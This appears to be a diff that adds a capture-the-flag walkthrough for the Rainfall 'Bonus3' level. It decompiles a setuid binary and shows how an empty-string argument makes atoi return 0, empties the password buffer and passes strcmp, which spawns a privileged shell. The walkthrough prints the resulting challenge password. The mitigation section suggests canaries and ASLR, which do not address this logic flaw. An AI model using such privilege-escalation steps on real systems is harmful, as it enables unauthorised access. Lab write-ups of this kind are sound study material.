@@ -1,0 +1,117 @@
+# Walkthrough Bonus3
+
+### Introduction
+Bonus3 is part of the Rainfall challenge series, where the goal is to escalate privileges by exploiting a vulnerable binary. This walk-through covers analyzing the binary, identifying vulnerabilities, and obtaining elevated access.
+
+### Binary Information
+The target is a 32-bit ELF executable with setuid permissions. When executed, it runs under the identity of its owner (`end`), making exploitation the final step in the entire Rainfall chain.
+
+### Security Checks
+Running `checksec` against the binary:
+```bash
+bonus3@RainFall:~$ checksec --file bonus3
+RELRO           STACK CANARY      NX            PIE             RPATH      RUNPATH      FILE
+No RELRO        No canary found   NX enabled    No PIE          No RPATH   No RUNPATH   bonus3
+```
+Observations:
+- **No RELRO:** GOT entries are writable — overwrite attacks on function pointers remain possible.
+- **No stack canary:** No integrity guard protects the return address from corruption.
+- **NX enabled:** The stack is **not** executable this time — shellcode injected into the buffer will not run. This rules out the stack-shellcode approach used in earlier levels.
+- **No PIE:** Addresses are fully static, keeping the memory layout predictable.
+
+### Source Code Analysis
+The decompiled source code:
+```c
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+#include <unistd.h>
+
+typedef unsigned char byte;
+
+int main(int argc, char **argv)
+
+{
+  int iVar1;
+  char *puVar2;
+  byte bVar3;
+  char local_98[16];
+  char local_57;
+  char local_56[66];
+  FILE *local_14;
+
+  bVar3 = 0;
+  local_14 = fopen("/home/user/end/.pass", "r");
+  puVar2 = local_98;
+  for (iVar1 = 0x21; iVar1 != 0; iVar1 = iVar1 + -1) {
+    *puVar2 = 0;
+    puVar2 = puVar2 + (uint)bVar3 * -2 + 1;
+  }
+  if ((local_14 == (FILE *)0x0) || (argc != 2)) {
+    iVar1 = -1;
+  } else {
+    fread(local_98, 1, 0x42, local_14);
+    local_57 = 0;
+    iVar1 = atoi(argv[1]);
+    *(char *)(local_98 + iVar1) = 0;
+    fread(local_56, 1, 0x41, local_14);
+    fclose(local_14);
+    iVar1 = strcmp((char *)local_98, argv[1]);
+    if (iVar1 == 0) {
+      execl("/bin/sh", "sh", 0);
+    } else {
+      puts(local_56);
+    }
+    iVar1 = 0;
+  }
+  return iVar1;
+}
+```
+
+Walking through the logic step by step:
+
+1. The program opens `/home/user/end/.pass` for reading.
+2. It zeroes out a local buffer region using a loop — clearing workspace before use.
+3. If the file fails to open, or fewer than two arguments are given, it exits with `-1`.
+4. It reads **66 bytes** (`0x42`) from the password file into `local_98`.
+5. It sets `local_57 = 0` — this null-terminates `local_98` at offset 23, capping the first read at 23 meaningful bytes.
+6. It converts `argv[1]` to an integer via `atoi`, stores the result as `iVar1`, then writes a null byte at `local_98 + iVar1` — a programmer-controlled null injection into the buffer.
+7. It reads another **65 bytes** (`0x41`) from the password file into `local_56`.
+8. It calls `strcmp(local_98, argv[1])`. If they match, it spawns `/bin/sh`.
+
+### Exploitation Strategy
+
+The gate is `strcmp((char *)local_98, argv[1]) == 0`. For that comparison to succeed, `local_98` (which holds the start of the password file) must equal `argv[1]`.
+
+The key line is:
+```c
+*(char *)(local_98 + iVar1) = 0;
+```
+This writes a null byte at position `iVar1` inside `local_98`. `iVar1` comes from `atoi(argv[1])`.
+
+If we pass an **empty string `""`** as `argv[1]`:
+- `atoi("")` returns **0**.
+- The null byte is therefore written at `local_98 + 0` — the very first byte of `local_98`.
+- `local_98` is now an empty string.
+- `strcmp("", "")` compares two empty strings — and that evaluates to **0** (equal).
+- The condition triggers, and `execl("/bin/sh", ...)` fires.
+
+No overflow, no shellcode, no GOT overwrite needed — just one subtle arithmetic consequence of passing an empty string through `atoi`.
+
+### Gaining Access
+
+```bash
+bonus3@RainFall:~$ ./bonus3 ""
+$ id
+uid=2013(bonus3) gid=2013(bonus3) euid=2014(end) egid=100(users) groups=2014(end),100(users),2013(bonus3)
+$ cat /home/user/end/.pass
+3321b6f81659f9a71c76616f606e4b50189cecfea611393d5d649f75e157353c
+$
+```
+### Mitigation Strategies
+* **Enable** stack canaries to detect return-address corruption.
+* Validate user input thoroughly — `atoi("")` returning 0 and producing a self-corrupting null write is a logic flaw, not a classic overflow.
+* Enable **ASLR** alongside NX to make any residual memory-corruption paths significantly harder to exploit.
+
+### Conclusion
+Bonus3 is a fitting finale for the Rainfall series. There is no buffer overflow, no shellcode, and no GOT overwrite — just a clever abuse of how `atoi` handles an empty string. When `argv[1]` is `""`, `atoi` yields 0, the null write zaps the very first byte of `local_98`, both sides of the `strcmp` become empty strings, and the shell spawns. It is a reminder that subtle logic errors in otherwise safe-looking code can be just as devastating as raw memory corruption.
